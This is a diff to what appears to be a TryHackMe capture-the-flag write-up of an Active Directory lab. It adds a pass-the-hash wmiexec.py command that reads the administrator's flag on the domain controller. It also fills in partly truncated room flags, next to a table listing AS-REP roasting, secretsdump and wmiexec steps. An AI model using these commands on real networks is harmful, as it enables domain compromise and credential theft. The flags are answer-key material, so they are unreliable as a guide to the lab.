@@ -61,7 +61,7 @@ krbtgt:502:...:<ntlm>:::
 ### 5. Pass-the-hash -> flags
 
 ```
-wmiexec.py -hashes ████████████████████████████████:<ntlm> \
+wmiexec.py -hashes aad3b4…:<ntlm> \
   'spookysec.local/Administrator@<dc>' 'cmd.exe /c type C:\Users\Administrator\Desktop\root.txt'
 ```
 
@@ -76,7 +76,7 @@ wmiexec.py -hashes ████████████████████�
 | 5 | AS-REP hash type / mode / password | `████` | GetNPUsers + hashcat 18200 |
 | 6 | SMB shares / file / decoded creds | `████` | `smbclient` + base64 |
 | 7 | dump method / admin hash | `████` | `secretsdump -just-dc-ntlm` |
-| 8 | three flags | `████` | `wmiexec -hashes` |
+| 8 | three flags | `TryHackMe{K3rb…}`, `TryHackMe{B4ck…}`, `TryHackMe{4cti…}` | `wmiexec -hashes` |
 
 ## Lessons
 
